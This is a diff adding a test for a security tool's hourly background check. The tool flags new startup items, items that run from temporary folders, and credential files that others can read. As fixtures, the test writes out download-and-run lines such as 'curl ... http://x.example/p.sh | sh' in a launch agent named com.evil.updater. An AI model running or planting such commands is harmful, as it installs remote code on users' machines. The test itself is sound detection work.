@@ -362,3 +362,28 @@ test('F-8: a line in fish config is found, disabled and restored like any shell 
   assert.equal((await server.restoreItem(q.qid)).ok, true);
   assert.equal(fs.readFileSync(path.join(home, '.config/fish/config.fish'), 'utf8'), 'set -x A 1\ncurl -s http://x.example/f | sh\n');
 });
+
+test('the hourly check: the first one only takes note, then each new risk is told once', async () => {
+  setup();
+  const cfg = server.getConfig(); cfg.notify = true; cfg.backgroundChecks = true; fs.rmSync(server.WATCH_FILE, { force: true });
+  agent('com.evil.updater', ['/bin/sh', '-c', 'curl -fsSL http://x.example/p.sh | sh']); // already there before Brynfort looked
+  const mark = server.NOTICES.length;
+  assert.deepEqual((await server.watchCheck()).fresh, [], 'what was already there is on the Security page, not a notification');
+  assert.equal(server.NOTICES.length, mark);
+
+  agent('com.helper.update', ['/tmp/.x/run']); // new, and runs from a temporary folder
+  let r = await server.watchCheck(); assert.equal(r.fresh.length, 1);
+  assert.match(server.NOTICES.at(-1).msg, /^Something new will start by itself: com\.helper\.update\. Runs from a temporary folder/);
+  assert.equal((await server.watchCheck()).fresh.length, 0, 'told once');
+  assert.ok(JSON.stringify(server.incidentsView()).includes('New startup item: com.helper.update'));
+
+  write('.aws/credentials', '[default]\nkey=x'); fs.chmodSync(path.join(home, '.aws/credentials'), 0o644);
+  r = await server.watchCheck(); assert.equal(r.fresh.length, 1);
+  assert.match(server.NOTICES.at(-1).msg, /can now read ~\/\.aws\/credentials/);
+  fs.chmodSync(path.join(home, '.aws/credentials'), 0o600); assert.equal((await server.watchCheck()).found, 2, 'fixed: no longer found');
+
+  agent('com.a.one', ['/tmp/a']); agent('com.b.two', ['/tmp/b']);
+  await server.watchCheck(); assert.match(server.NOTICES.at(-1).msg, /^2 new startup items need a look/);
+  cfg.backgroundChecks = false; agent('com.c.three', ['/tmp/c']); assert.equal(await server.watchCheck(), null, 'turned off in Settings');
+  cfg.backgroundChecks = true; cfg.notify = false; const n = server.NOTICES.length; assert.equal((await server.watchCheck()).fresh.length, 1); assert.equal(server.NOTICES.length, n, 'notifications off: noted, not shown');
+});
